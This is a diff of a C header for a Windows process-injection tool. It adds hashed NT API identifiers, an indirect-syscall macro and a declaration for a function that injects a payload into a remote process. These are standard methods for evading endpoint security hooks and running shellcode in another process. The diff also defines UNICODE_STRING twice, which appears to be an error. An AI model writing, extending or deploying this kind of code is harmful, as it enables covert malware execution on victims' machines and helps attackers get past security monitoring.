@@ -1,12 +1,19 @@
 #pragma once
 #include <Windows.h>
 #include <stdio.h>
+#include <stdint.h>
+#include <TlHelp32.h>
 
-#define          NtAllocateVirtualMemory_HASH    0xF783B8EC
-#define          ntdll_dll_HASH                  0x70E61753
+#define          NtAllocateVirtualMemory_HASH    0xE0762FEB
+#define          NtWriteVirtualMemory_HASH       0xE4879939
+#define          NtCreateThreadEx_HASH           0x2073465A
+#define          NtProtectVirtualMemory_HASH     0x5C2D1A97
+#define          NtWaitForSingleObject_HASH      0xDD554681
+#define          ntdll_dll_HASH                  0x84C05E40
 
-#define JMP_OPCODE 0xE9
-#define SEARCH_RANGE 500
+#define CRC_HASH 0xEDB88320
+
+#define SEARCH_RANGE 0x100
 #define DOWN 32
 #define UP -32
 
@@ -20,7 +27,39 @@
 #define WARN(MSG, ...) fprintf(stderr, "[-] " MSG "\n", ##__VA_ARGS__)
 #define CHAR(MSG, ...) printf("[>] Press <Enter> to "		MSG "\n", ##__VA_ARGS__)
 #define PRINT_ERROR(MSG, ...) fprintf(stderr, "[!] " MSG " Failed! Error: 0x%lx""\n", GetLastError())
-#define NTERROR(MSG, ...) fprintf(stderr, "[!] " MSG " Failed! Error: 0x%08X""\n", Status)
+#define NT_ERROR(MSG, ...) fprintf(stderr, "[!] " MSG " Failed! Error: 0x%08X""\n", Status)
+
+extern VOID InitializeSyscalls(DWORD SSN, PVOID SyscallGate);
+extern NTSTATUS ExecuteIndirect(...);
+
+#define RUN_SYSCALL(Status, FunctionHash, ...)                      \
+    do {                                                            \
+        Syscaller SysGate = { 0 };                                  \
+        if (!ResolveIndirectSyscall((FunctionHash), &SysGate))      \
+        {                                                           \
+            PRINT_ERROR("ResolveIndirectSyscall");                  \
+            break;                                                  \
+        }                                                           \
+        InitializeSyscalls(SysGate.SSN, SysGate.SyscallGate);      \
+        (Status) = ((NTSTATUS(*)(...))ExecuteIndirect)(__VA_ARGS__);\
+    } while(0)
+
+typedef struct _UNICODE_STRING
+{
+    USHORT Length;
+    USHORT MaximumLength;
+    _Field_size_bytes_part_opt_(MaximumLength, Length) PWCH Buffer;
+} UNICODE_STRING, * PUNICODE_STRING;
+
+typedef struct _OBJECT_ATTRIBUTES
+{
+    ULONG Length;
+    HANDLE RootDirectory;
+    PUNICODE_STRING ObjectName;
+    ULONG Attributes;
+    PVOID SecurityDescriptor; // PSECURITY_DESCRIPTOR;
+    PVOID SecurityQualityOfService; // PSECURITY_QUALITY_OF_SERVICE
+} OBJECT_ATTRIBUTES, * POBJECT_ATTRIBUTES;
 
 typedef struct _UNICODE_STRING {
     USHORT Length;                             // +0x00
@@ -83,38 +122,25 @@ typedef struct _PEB {
     ULONG                         SessionId;
 } PEB, * PPEB;
 
-extern VOID InitializeSyscalls(DWORD SystemServiceNumber, PVOID SyscallInstruction);
-extern NTSTATUS ExecuteIndirect(...);
-
 typedef struct
 {
 
-    BOOLEAN SyscallHook;
+    PVOID		NtExportAddress;	// Nt Function Address
+    PVOID		SyscallGate;		// Syscall instruction
+    uint16_t	SSN;
 
-    struct
-    {
+} Syscaller;
 
-        DWORD SyscallNumber;
-        PVOID SyscallInstruction;
-        PVOID FunctionAddress;
-
-    } SyscallInfo;
-
-} SyscallInfo, * pSyscallInfo;
-
-PVOID LoadDllModule
+BOOLEAN
+ResolveIndirectSyscall
 (
-    _In_ DWORD DllModuleHash
+    _In_	uint64_t	FunctionHash,
+    _Out_	Syscaller* SyscallGate
 );
 
-BOOLEAN InvokeSyscalls
+BOOLEAN
+RemoteIndirectSyscallInjection
 (
-    _In_ pSyscallInfo SyscallConfig,
-    _In_ PVOID BaseAddress,
-    _In_ DWORD ApiHash
-);
-
-BOOLEAN ExecuteIndirectSyscalls
-(
+    _In_ PVOID Payload,
     _In_ SIZE_T PayloadSize
 );
